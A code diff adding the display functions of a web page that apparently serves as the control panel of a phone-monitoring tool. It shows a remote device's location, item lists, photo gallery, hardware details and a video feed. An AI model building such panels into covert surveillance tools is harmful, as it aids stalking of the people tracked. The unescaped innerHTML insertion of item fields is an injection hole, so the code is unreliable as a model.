+function hideAll(){stopCall();hideOvls();document.getElementById('vid').style.display='none';document.getElementById('ph').style.display='flex';document.getElementById('badge').style.display='none';document.getElementById('siglab').textContent='NO SIGNAL';document.getElementById('infop').classList.remove('show');}
+
+function showLoc(lat,lng,acc){
+  showOvl('ovl-loc','📍 LOCATION','bo2');
+  document.getElementById('coords').textContent=`Lat: ${lat.toFixed(6)}\nLng: ${lng.toFixed(6)}\nAccuracy: ~${Math.round(acc)}m`;
+  document.getElementById('maplink').href=`https://www.google.com/maps?q=${lat},${lng}`;
+  log('Location ✅','s');
+}
+
+function showList(list,icon,title){
+  const c=document.getElementById('dcont');c.innerHTML='';
+  const h=document.createElement('div');
+  h.style.cssText='font-size:11px;font-weight:800;color:var(--accent);margin-bottom:8px';
+  h.textContent=icon+' '+title;c.appendChild(h);
+  if(!list||!list.length){const d=document.createElement('div');d.style.cssText='color:var(--muted);font-size:11px';d.textContent='No data';c.appendChild(d);}
+  else list.forEach(item=>{const d=document.createElement('div');d.className='di';d.innerHTML=`<div class="dit">${item.title||item.name||'?'}</div><div class="dis">${item.sub||item.body||''}</div>`;c.appendChild(d);});
+  showOvl('ovl-data',icon+' '+title,'bt2');
+  log(title+' ✅','s');
+}
+
+function showGal(list){
+  const g=document.getElementById('ggrid');g.innerHTML='';
+  if(!list||!list.length){log('No photos','w');return;}
+  list.forEach(item=>{const img=document.createElement('img');img.className='gimg';img.src=item.thumbnail||item.url;g.appendChild(img);});
+  showOvl('ovl-gal','🖼️ GALLERY','bp2');
+  log('Gallery ✅','s');
+}
+
+function showInfo(info){
+  const p=document.getElementById('infop'),g=document.getElementById('igrid');
+  p.classList.add('show');g.innerHTML='';
+  const L={device:'Device',os:'OS',browser:'App',battery:'Battery',charging:'Charging',memory:'RAM',cores:'Cores',screenWidth:'Width',screenHeight:'Height',language:'Lang',timezone:'TZ',online:'Online'};
+  Object.entries(info).forEach(([k,v])=>{if(!L[k])return;const d=document.createElement('div');d.className='ic';d.innerHTML=`<div class="ik">${L[k]}</div><div class="iv">${v}</div>`;g.appendChild(d);});
+  log('Info ✅','s');
+}
+</script>
+</body>
+</html>
